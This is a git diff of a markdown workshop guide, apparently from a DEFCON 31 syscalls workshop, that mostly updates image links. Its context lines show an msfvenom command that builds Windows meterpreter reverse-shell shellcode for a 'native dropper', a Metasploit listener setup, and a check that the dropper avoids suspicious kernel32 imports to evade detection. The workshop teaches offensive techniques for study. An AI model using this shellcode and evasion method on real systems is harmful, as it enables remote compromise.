@@ -153,10 +153,14 @@ Again, we will create our meterpreter shellcode with msfvenom in Kali Linux. To 
 ```
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Kali LPORT=80 -f c > /tmp/shellcode.txt
 ```
-<img width="696" alt="02" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f61ce8c6-06f2-4b02-bcc5-d401d6f157f4">
 
-The shellcode can then be copied into the native dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.<p align="center">
-<img width="479" alt="image" src="https://user-images.githubusercontent.com/50073731/235414557-d236582b-5bab-4754-bd12-5f7817660c3a.png">
+<p align="center">
+<img width="696" alt="02" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f61ce8c6-06f2-4b02-bcc5-d401d6f157f4">
+</p>
+
+The shellcode can then be copied into the native dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
+<p align="center">
+<img width="479" alt="03" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/9b89ca2e-ac2f-4ed5-8c0f-44e2cd23142b">
 </p>
 </details>    
 
@@ -180,7 +184,7 @@ set exitonsession false
 run
 ```
 <p align="center">
-<img width="510" alt="image" src="https://user-images.githubusercontent.com/50073731/235358630-09f70617-5f6e-4f17-b366-131f8efe19d7.png">
+<img width="510" alt="04" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/8722bc0a-8a98-41cf-8bc0-716d8f870042">
 </p>
 </details>
  
@@ -189,8 +193,7 @@ Once the listener has been successfully started, you can run your compiled nativ
 <details>
     
 <p align="center">
-<img width="674" alt="image" src="https://user-images.githubusercontent.com/50073731/235369228-84576762-b3b0-4cf7-a265-538995d42c40.png">
-</p>
+<img width="674" alt="05" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c3900a42-a5c8-450f-89f3-f0eebae13f9e"></p>
 </details>
 
 
@@ -213,8 +216,7 @@ dumpbin /imports medium_level.exe
 Compared to the Win32 dropper, you can see that the native dropper **no longer imports** the Windows APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread``, and ``WaitForSingleObject`` from ``kernel32.dll``. This was expected and is correct.
      
 <p align="center">
-<img width="729" alt="image" src="https://user-images.githubusercontent.com/50073731/235374656-117e0468-cd4d-4832-afb7-599cf94d2f1b.png">
-</p>
+<img width="729" alt="06" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1faed112-5c1f-4edf-a4d3-2ba5a7d2c43e"></p>
 </details>    
 
      
@@ -225,12 +227,11 @@ The first step is to run your native dropper, check that the .exe is running and
 Then we open x64dbg and attach to the running process, note that if you open the native dropper directly in x64dbg you need to run the assembly first.
           
 <details>
-<p align="center">
-<img width="900" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a8509e63-ddea-4dee-894f-b2266bb3e504.png">
-</p>
-<p align="center">
-<img width="900" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/be7fcea9-cac7-4aa6-8e59-d7170e63a1d5.png">     
-</p>            
+![07](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/4e817f9e-c9e8-4f08-a0ff-fe3c4a315bf0)
+
+![08](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/d54ea8e3-f468-44a6-8992-cd28a8680a9b)
+
+        
 </details>    
 
 #### Task
